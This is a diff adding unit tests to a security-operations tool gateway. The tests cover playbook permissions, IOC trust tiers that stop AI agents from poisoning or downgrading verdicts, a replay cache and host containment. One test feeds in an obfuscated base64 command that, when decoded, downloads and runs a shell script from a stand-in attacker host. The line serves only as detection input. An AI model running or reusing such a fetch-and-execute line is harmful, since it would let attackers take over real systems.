@@ -80,10 +80,12 @@ class ToolGatewayTests(unittest.TestCase):
         self.assertIn('id="tab-cmd"', html.text)
         self.assertIn('id="tab-vt"', html.text)
         self.assertIn('id="tab-ioc"', html.text)
+        self.assertIn('id="tab-twin"', html.text)
         self.assertIn('id="iocAuditBody"', html.text)
+        self.assertIn('id="twinAuditBody"', html.text)
         ov = self.client.get("/api/overview")
         self.assertEqual(ov.status_code, 200)
-        self.assertEqual(len(ov.json()["tools"]), 10)
+        self.assertEqual(len(ov.json()["tools"]), 26)
 
     def test_playbook_policy_enforcement(self):
         with patch.object(gw, "ENFORCE_PLAYBOOK_POLICY", True):
@@ -193,6 +195,139 @@ class ToolGatewayTests(unittest.TestCase):
             deleted = self.client.delete(f"/api/iocs/{ioc_id}")
             self.assertEqual(deleted.status_code, 200)
             self.assertEqual(self.client.get("/api/iocs").json()["total"], 0)
+
+    def test_pb004_linux_pbac_and_base64_decode(self):
+        # PB-004 allows cmd.analyze_commandline and decodes Unix UTF-8 base64 -d
+        r = self.client.post("/tools/cmd.analyze_commandline/invoke", json={
+            "case_id": "CASE-LNX-1",
+            "playbook_id": "PB-004",
+            "arguments": {
+                "process_name": "/usr/bin/bash",
+                "parent_process": "/usr/sbin/nginx",
+                "command_line": "bash -c 'echo Y3VybCBodHRwOi8vZXZpbC5pbnZhbGlkL3NoZWxsLnNoIHwgYmFzaA== | base64 -d | bash'",
+            },
+        })
+        self.assertEqual(r.status_code, 200)
+        res = r.json()["result"]
+        self.assertEqual(res["severity"], "HIGH")
+        self.assertTrue(any("evil.invalid/shell.sh" in d["decoded"] for d in res["decoded_strings"]))
+        self.assertIn("evil.invalid", res["extracted_iocs"]["domains"])
+        # PB-004 MUST block email/phishing tools
+        for forbidden in ("phish.analyze_payload", "siem.correlate_user_email"):
+            deny = self.client.post(f"/tools/{forbidden}/invoke", json={
+                "case_id": "CASE-LNX-1",
+                "playbook_id": "PB-004",
+                "arguments": {},
+            })
+            self.assertEqual(deny.status_code, 403)
+
+    def test_n1_two_tier_ioc_and_n4_replay_cache(self):
+        from pathlib import Path
+        from tempfile import TemporaryDirectory
+
+        with TemporaryDirectory() as tmpdir, \
+             patch.object(gw, "IOC_DB_PATH", Path(tmpdir) / "iocs.db"), \
+             patch.object(gw, "REPLAY_CACHE_PATH", Path(tmpdir) / "replay.db"):
+            # 1. AI cannot poison known-good allowlisted IOC
+            kg = self.client.post("/tools/ioc.store/invoke", json={
+                "case_id": "C1", "playbook_id": "PB-002",
+                "arguments": {"ioc": "8.8.8.8", "verdict": "MALICIOUS", "description": "Poison attempt"},
+            }).json()["result"]
+            self.assertEqual(kg["status"], "blocked_allowlisted")
+
+            # 2. AI stores normal IOC as PROVISIONAL (not VERIFIED)
+            st = self.client.post("/tools/ioc.store/invoke", json={
+                "case_id": "C1", "playbook_id": "PB-002",
+                "arguments": {"ioc": "c2.bad.invalid", "verdict": "MALICIOUS", "description": "Suspected C2"},
+            }).json()["result"]
+            self.assertEqual(st["trust_tier"], "PROVISIONAL")
+            ioc_id = st["record"]["id"]
+
+            # 3. Analyst promotes to VERIFIED
+            ver = self.client.post(f"/api/iocs/{ioc_id}/verify", json={"reviewer": "Alice"})
+            self.assertEqual(ver.status_code, 200)
+            self.assertEqual(ver.json()["record"]["trust_tier"], "VERIFIED")
+
+            # 4. AI cannot overwrite/downgrade a VERIFIED entry
+            ov = self.client.post("/tools/ioc.store/invoke", json={
+                "case_id": "C2", "playbook_id": "PB-002",
+                "arguments": {"ioc": "c2.bad.invalid", "verdict": "BENIGN", "description": "Downgrade attempt"},
+            }).json()["result"]
+            self.assertEqual(ov["action"], "corroborated_verified")
+            self.assertEqual(ov["verdict"], "MALICIOUS")
+            self.assertEqual(ov["trust_tier"], "VERIFIED")
+
+            # 5. N4 replay cache record -> replay
+            with patch.object(gw, "REPLAY_CACHE_MODE", "record"):
+                gw._replay_put("vt.lookup_ioc", {"ioc": "x.invalid"}, {"status": "ok", "verdict": "CLEAN"})
+            with patch.object(gw, "REPLAY_CACHE_MODE", "replay"):
+                self.assertEqual(gw._replay_get("vt.lookup_ioc", {"ioc": "x.invalid"})["verdict"], "CLEAN")
+
+    def test_m45_digital_twin_pbac_and_containment(self):
+        from pathlib import Path
+        from tempfile import TemporaryDirectory
+        from digital_twin import DigitalTwinStore
+
+        with TemporaryDirectory() as tmpdir, \
+             patch.object(gw, "DIGITAL_TWIN", DigitalTwinStore(Path(tmpdir) / "twin.db")), \
+             patch.object(gw, "ENFORCE_PLAYBOOK_POLICY", True):
+            # 1. ITSM ticket verification: real seeded ticket vs spoofed ticket
+            real_t = self.client.post("/tools/itsm.lookup_ticket/invoke", json={
+                "case_id": "C-DT-1", "playbook_id": "PB-002",
+                "agent_name": "ITSM Twin Agent (PB-002)", "model_used": "nvidia/nemotron-3.5-lightning:free",
+                "arguments": {"ticket_id": "INC0048291"},
+            })
+            self.assertEqual(real_t.status_code, 200)
+            self.assertTrue(real_t.json()["result"]["verified"])
+            self.assertEqual(gw.AUDIT_LOG[0]["agent_name"], "ITSM Twin Agent (PB-002)")
+            self.assertEqual(gw.AUDIT_LOG[0]["model_used"], "nvidia/nemotron-3.5-lightning:free")
+            self.assertEqual(gw.AUDIT_LOG[0]["category"], "ITSM (Twin)")
+
+            fake_t = self.client.post("/tools/itsm.lookup_ticket/invoke", json={
+                "case_id": "C-DT-1", "playbook_id": "PB-002", "arguments": {"ticket_id": "INC9999999"},
+            })
+            self.assertEqual(fake_t.status_code, 200)
+            self.assertFalse(fake_t.json()["result"]["verified"])
+
+            # 2. CMDB lookup returns seeded prod asset
+            asset = self.client.post("/tools/cmdb.get_asset_context/invoke", json={
+                "case_id": "C-DT-1", "playbook_id": "PB-002", "arguments": {"host": "win-srv-04"},
+            })
+            self.assertEqual(asset.status_code, 200)
+            self.assertTrue(asset.json()["result"]["found"])
+            self.assertEqual(asset.json()["result"]["criticality"], "tier1_prod")
+
+            # 3. mail.search_similar_campaign blocked under PB-002
+            blocked = self.client.post("/tools/mail.search_similar_campaign/invoke", json={
+                "case_id": "C-DT-1", "playbook_id": "PB-002", "arguments": {"sender_domain": "evil.invalid"},
+            })
+            self.assertEqual(blocked.status_code, 403)
+
+            # 4. Signed allowlist check
+            sig = self.client.post("/tools/ti.check_signed_allowlist/invoke", json={
+                "case_id": "C-DT-1", "playbook_id": "PB-002",
+                "arguments": {"image_path": r"C:\Windows\System32\svchost.exe", "signature": "Microsoft Windows", "signed": True},
+            })
+            self.assertEqual(sig.status_code, 200)
+            self.assertTrue(sig.json()["result"]["allowlisted"])
+
+            # 5. Stateful containment write-lane: contain -> stats/CMDB show ACTIVE -> release -> RELEASED
+            c_res = self.client.post("/writeback/contain", json={
+                "target_type": "host", "target_val": "win-srv-04", "action": "ISOLATED",
+                "reason": "LSASS dump", "case_id": "C-DT-1", "actor": "Alice",
+            })
+            self.assertEqual(c_res.status_code, 200)
+            self.assertEqual(c_res.json()["record"]["action"], "ISOLATED")
+            self.assertEqual(c_res.json()["record"]["status"], "ACTIVE")
+
+            stats = self.client.get("/api/twin/stats").json()["stats"]
+            self.assertEqual(stats["active_containments"], 1)
+
+            r_res = self.client.post("/writeback/release", json={
+                "target_type": "host", "target_val": "win-srv-04", "actor": "Alice",
+            })
+            self.assertEqual(r_res.status_code, 200)
+            self.assertEqual(r_res.json()["record"]["status"], "RELEASED")
 
 
 if __name__ == "__main__":
